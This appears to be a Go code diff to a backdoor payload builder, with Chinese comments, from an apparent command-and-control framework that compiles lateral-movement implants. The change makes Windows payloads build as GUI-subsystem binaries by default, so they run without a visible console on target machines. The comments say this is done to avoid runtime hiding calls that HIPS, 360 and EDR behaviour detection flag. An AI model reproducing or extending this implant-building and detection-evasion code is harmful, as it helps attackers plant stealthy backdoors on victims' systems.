@@ -53,6 +53,12 @@ const (
 	compileTrimpath = "trimpath"
 	// compileWin7 是按 Windows 7 兼容目标编译（用 go 1.20 工具链）。
 	compileWin7 = "win7"
+	// compileConsole 显式保留控制台窗口（仅调试用）。
+	//
+	// Windows 目标默认用 `-H=windowsgui` 把 PE 子系统设成 GUI：双击/被投递执行
+	// 时不会创建控制台窗口（黑色窗口），从源头避免运行期调用
+	// ShowWindow/FreeConsole 这类容易被 HIPS 盯上的“隐藏窗口”手法。
+	compileConsole = "console"
 )
 
 // artifact 是一次编译产物。
@@ -219,6 +225,18 @@ func (b *payloadBuilder) menu(targetOS, targetArch string) (*pb.BuilderMenu, err
 	if !shellcodeOption.Enabled {
 		shellcodeOption.DisabledReason = "仅支持 windows/amd64 目标（进程注入与克隆是 Windows x64 专用能力）"
 	}
+	// 默认 GUI 子系统已经隐藏控制台窗口；console 选项只给调试用（会露出黑窗，
+	// 且更容易被 360/EDR 的行为检测命中，不建议在目标机上使用）。
+	consoleOption := &pb.BuilderOption{
+		Value: compileConsole,
+		Label: "保留控制台窗口（调试）",
+		Help: "默认把 PE 子系统设为 GUI（Windows 目标不创建控制台窗口，避免黑窗，也不调用运行期隐藏 API）；" +
+			"勾选后保留控制台窗口，仅用于调试，不建议在目标上使用。",
+		Enabled: targetOS == "windows",
+	}
+	if !consoleOption.Enabled {
+		consoleOption.DisabledReason = "仅 Windows 目标有控制台窗口问题"
+	}
 	menu := &pb.BuilderMenu{
 		MenuVersion: workersdk.BuilderMenuVersion,
 		Os:          targetOS,
@@ -247,6 +265,7 @@ func (b *payloadBuilder) menu(targetOS, targetArch string) (*pb.BuilderMenu, err
 			Options: []*pb.BuilderOption{
 				{Value: compileTrimpath, Label: "去除构建路径", Help: "用 -trimpath 去掉源码绝对路径。", Enabled: true, DefaultSelected: true},
 				{Value: compileWin7, Label: "Windows 7 兼容", Help: "用 go 1.20 工具链编译，产物可在 Windows 7 上运行。", Enabled: true, DefaultSelected: false},
+				consoleOption,
 			},
 		},
 		PayloadGeneration: &pb.BuilderSection{
@@ -460,6 +479,29 @@ func menuHasOption(section *pb.BuilderSection, value string) bool {
 	return false
 }
 
+// buildLDFlags 返回 go build 的 -ldflags 值。
+//
+// Windows 目标默认追加 `-H=windowsgui`：把 PE 子系统设为 GUI，进程启动时系统
+// 不分配控制台，也就没有黑色控制台窗口。控制台调试构建可显式传 compileConsole
+// 保留窗口。
+func buildLDFlags(targetOS string, compileOptions []string) string {
+	flags := "-s -w"
+	if targetOS == "windows" && !hasCompileOption(compileOptions, compileConsole) {
+		flags += " -H=windowsgui"
+	}
+	return flags
+}
+
+// hasCompileOption 判断编译选项列表里是否包含指定项（忽略首尾空白）。
+func hasCompileOption(options []string, want string) bool {
+	for _, opt := range options {
+		if strings.TrimSpace(opt) == want {
+			return true
+		}
+	}
+	return false
+}
+
 // leafConfig 是编译进横向叶子载荷的配置（beacon.json 的等价物）。
 //
 // 字段名与形状必须与后门模块的 config 结构逐字一致：载荷里带的是 base64 的
@@ -601,7 +643,10 @@ func (b *payloadBuilder) compile(ctx context.Context, targetOS, targetArch strin
 	outPath := filepath.Join(workDir, filename)
 
 	// 标志必须全在包路径之前：go build 把 "." 之后的参数当成包路径。
-	args := []string{"build", "-trimpath", "-ldflags", "-s -w"}
+	//
+	// Windows 目标默认 `-H=windowsgui`：PE 子系统是 GUI，系统不会为进程创建
+	// 控制台窗口（从源头消除黑窗），也不需要任何运行期“隐藏窗口”调用。
+	args := []string{"build", "-trimpath", "-ldflags", buildLDFlags(targetOS, compileOptions)}
 	// 注入配置：用 overlay 替换掉后门模块里的 config_default.go。
 	//
 	// 不用 -ldflags "-X main.embeddedConfig=…"：配置会进编译进程的 argv，
